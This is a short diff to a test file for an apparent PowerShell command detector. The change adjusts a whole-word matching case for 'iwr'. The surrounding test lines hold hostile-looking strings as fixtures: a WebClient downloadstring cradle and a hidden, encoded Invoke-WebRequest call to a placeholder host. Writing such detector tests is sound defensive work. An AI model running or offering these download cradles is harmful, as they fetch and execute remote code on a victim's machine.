@@ -56,4 +56,4 @@ def run(lab, check):
     check("plain download", ["download"], s, "powershell (new-object net.webclient).downloadstring('http://x')")
     check("hidden inside the encoding", ["download", "encoded", "hidden"], s,
           "powershell -W Hidden -e " + enc("IWR http://x"))
-    check("iwr must be a whole word", [], s, "powershell Get-Item firwood.txt")
+    check("iwr must be a whole word", [], s, "powershell Get-Item myiwrfile.txt")
